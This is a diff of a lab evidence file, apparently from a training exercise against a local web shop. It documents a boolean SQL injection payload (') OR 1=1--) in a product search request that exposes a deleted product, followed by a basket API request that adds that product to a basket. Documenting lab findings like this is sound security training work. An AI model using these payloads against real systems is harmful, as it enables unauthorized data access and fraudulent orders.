@@ -1,22 +1,53 @@
-# SQLi-002 request evidence
+## Deleted Product Filter Bypass — Request Evidence
 
-## Baseline request
-GET /rest/products/search?q=test123 HTTP/1.1
+### Normal search request
+
+```http
+GET /rest/products/search?q=Christmas%20Super-Surprise-Box%20%282014%20Edition%29 HTTP/1.1
 Host: 127.0.0.1:42000
 Accept: application/json, text/plain, */*
+```
 
-Expected observed baseline from this lab run:
+Observed result:
 - HTTP 200 OK
-- JSON success response
-- data: []
+- Product not returned
 
-## Boolean logic test request (as shown in Burp screenshot)
-GET /rest/products/search?q=%27%29%29%20OR%201=1-- HTTP/1.1
+### Boolean SQL injection request
+
+```http
+GET /rest/products/search?q=%27%29%20OR%201=1-- HTTP/1.1
 Host: 127.0.0.1:42000
 Accept: application/json, text/plain, */*
+```
 
-Decoded q value:
-')) OR 1=1--
+Decoded payload:
 
-Note:
-Keep the exact raw request from Burp (including headers/cookies) in your private evidence if needed. Redact session cookies and authorization tokens before committing them publicly.
+```sql
+') OR 1=1--
+```
+
+Observed result:
+- HTTP 200 OK
+- Broad product list returned
+- Deleted Christmas product ID 10 appeared in the response
+
+### Basket API request
+
+```http
+POST /api/BasketItems HTTP/1.1
+Host: 127.0.0.1:42000
+Content-Type: application/json
+Authorization: Bearer [REDACTED]
+
+{
+  "BasketId": "2",
+  "ProductId": 10,
+  "quantity": 1
+}
+```
+
+Observed result:
+- HTTP 200 OK
+- Deleted Christmas product successfully added to basket
+
+Note: Checkout completion was not confirmed during this test.
